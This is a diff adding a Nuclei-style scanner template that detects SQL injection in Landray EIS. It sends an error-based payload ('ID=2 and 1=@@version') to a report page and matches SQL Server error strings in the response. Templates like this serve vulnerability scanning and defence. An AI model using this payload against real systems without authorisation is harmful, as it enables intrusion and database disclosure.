@@ -1,0 +1,21 @@
+id: landray-eis-sqli
+info:
+  name: Landray EIS - SQL Injection
+  severity: high
+  tags:
+  - landray
+  - eims
+  - sqli
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/SM/rpt_listreport_definefield.aspx?ID=2%20and%201=@@version--+'
+  matchers-condition: or
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - Microsoft SQL Server
+    - SqlException
